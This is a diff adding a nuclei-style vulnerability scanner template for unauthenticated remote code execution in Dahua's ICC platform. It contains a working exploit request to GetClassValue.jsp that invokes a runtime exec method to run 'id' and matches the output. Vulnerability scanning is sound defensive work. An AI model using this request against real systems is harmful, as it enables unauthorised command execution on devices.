@@ -1,0 +1,30 @@
+id: dahua-icc-getclassvalue-rce
+name: Dahua 'GetClassValue' - Remote Code Execution
+author: ProjectDiscoveryAI
+severity: critical
+description: Remote Code Execution Vulnerability in Dahua Intelligent IoT Integrated Management Platform via GetClassValue.jsp.
+tags:
+- rce
+- java
+- dahua
+- iot
+- unauth
+- vuln
+- nuclei
+references:
+- https://github.com/zan8in/afrog/blob/main/pocs/afrog-pocs/vulnerability/dahua-icc-getclassvalue-rce.yaml
+info:
+  cwe-id: CWE-78
+  imported-from: nuclei
+requests:
+- raw:
+  - "POST /evo-apigw/admin/API/Developer/GetClassValue.jsp HTTP/1.1\nHost: {{Host}}\nContent-Type: application/json\n\n{\n    \"data\": {\n        \"clazzName\": \"com.dahua.admin.util.RuntimeUtil\",\n        \"methodName\": \"syncexecReturnInputStream\",\n        \"fieldName\": [\"id\"]\n    }\n}"
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:uid=([0-9(a-z)]+) gid=([0-9(a-z)]+))
+  - type: status
+    status:
+    - 200
